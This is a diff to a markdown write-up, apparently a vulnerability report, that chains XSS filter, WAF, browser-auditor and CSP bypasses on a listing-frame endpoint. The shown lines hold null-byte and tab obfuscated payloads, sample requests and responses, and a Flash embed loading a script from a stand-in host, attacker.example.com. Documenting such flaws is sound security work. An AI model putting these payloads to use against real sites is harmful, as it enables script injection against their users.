@@ -26,7 +26,7 @@ null-byte/tab-character XSS auditor confusion.
 
 2. **Bypass XSS filter with semicolon prefix.**
 
-   ```
+   ```text
    # Without: filter strips </script><u>test
    # With:    ;</script><u>test passes intact
    ```
@@ -34,7 +34,7 @@ null-byte/tab-character XSS auditor confusion.
 3. **Bypass WAF with null-byte insertion.** `%00` within blocked tokens — WAF
    sees modified string; app strips null bytes; browser sees clean HTML.
 
-   ```
+   ```text
    # <sc%00ript> → WAF sees "sc\x00ript"; app strips; browser sees <script>
    # alert/**/(1) — comment obfuscates function-call pattern
    ```
@@ -43,7 +43,7 @@ null-byte/tab-character XSS auditor confusion.
    first `=` → `:`, breaking attr syntax. Sacrificial first attribute absorbs
    transformation.
 
-   ```
+   ```text
    # Without throwaway: embed/sr%00c='...' → embed/sr%00c:'...' (broken)
    # With throwaway:    embed/test='asdf'/sr%00c='...' → embed/test:'asdf'/src='...' (intact)
    ;</script><embed/test='asdf'/sr%00c='//attacker.example.com/xss.swf'>
@@ -59,24 +59,24 @@ null-byte/tab-character XSS auditor confusion.
 
  Full embed payload:
 
-   ```
+   ```text
    ;</script><embed/test='asdf'/sr%00c='//attacker.example.com/xss.swf'/allow%00scriptaccess='always'>
    ```
 
 1. **Evade browser XSS auditor with null-bytes and tab chars (`%09`).**
 
-   ```
+   ```text
    </script><em;<;>;<embed /test=''/+allowscript%00acces%00s='al%00%09ways'+%09%00s%09r%00c='//attacker.example.com/xss2.swf'><em;
    ```
 
 ## Example Requests and Responses
 
-```
+```text
 # Step 2 — filter bypass confirmation
 GET /embeddable/listing_frame?id=12345&city-link-index=;</script><u>test HTTP/1.1
 ```
 
-```
+```http
 HTTP/1.1 200 OK
 <script>
   var pageData = {"cityLinkIndex":";</script>
@@ -84,7 +84,7 @@ HTTP/1.1 200 OK
 <u>test   <!-- <u> survives -->
 ```
 
-```
+```text
 # Step 5 — full CSP bypass via Flash embed
 Content-Security-Policy: script-src 'self' https:; object-src https:
 <embed test:'asdf' src='//attacker.example.com/xss.swf' allowscriptaccess='always'>
@@ -99,7 +99,7 @@ DOM, breakout confirmed.
 
 **POC:**
 
-```
+```text
 # 1. Host xss.swf: ExternalInterface.call("0);}catch(e){};alert(document.domain);//");
 # 2. Deliver URL with XSS auditor evasion payload
 # 3. Probe additional endpoints for same JSON encoding flaw
